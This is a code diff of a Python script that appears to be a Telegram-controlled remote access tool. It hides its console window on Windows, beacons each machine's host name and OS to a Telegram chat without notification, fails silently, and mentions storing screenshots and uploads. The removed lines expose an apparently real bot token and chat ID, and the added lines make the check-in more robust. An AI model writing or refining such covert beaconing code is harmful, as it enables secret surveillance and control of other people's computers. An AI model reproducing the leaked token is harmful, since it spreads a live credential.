@@ -15,8 +15,14 @@ if sys.platform == 'win32':
         if hwnd: ctypes.windll.user32.ShowWindow(hwnd, 0)
     except: pass
 
-BOT_TOKEN = "8699786611:AAFR2I2w82zju8Oy4KIfTZFb1lluehwpmyI"
-CHAT_ID = 1730885686
+_CONFIG_PATH = Path(__file__).with_name("config.json")
+try:
+    _CONFIG = json.loads(_CONFIG_PATH.read_text())
+except Exception:
+    _CONFIG = {}
+
+BOT_TOKEN = _CONFIG.get("bot_token", "")
+CHAT_ID = _CONFIG.get("admin_chat_id", 0)
 DEVICE_ID = f"{platform.node()}_{socket.gethostname()}"
 
 # Use writable directory for local data only (screenshots, uploads)
@@ -36,11 +42,16 @@ def register_device():
         if not bot: init_bot()
         # Send registration message with hashtag for bot to parse
         message = f"#DEVICE_REGISTER\nID: {DEVICE_ID}\nHost: {platform.node()}\nOS: {platform.system()} {platform.release()}\nTime: {datetime.now().isoformat()}"
-        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
+        # Use timeout - fail fast if bot not running
+        loop.run_until_complete(asyncio.wait_for(
+            bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True),
+            timeout=3.0
+        ))
         print(f"✓ Device registered: {DEVICE_ID}")
-    except Exception as e:
+        return True
+    except:
         # Silently fail - bot might not be running yet
-        pass
+        return False
 
 def init_bot():
     global bot
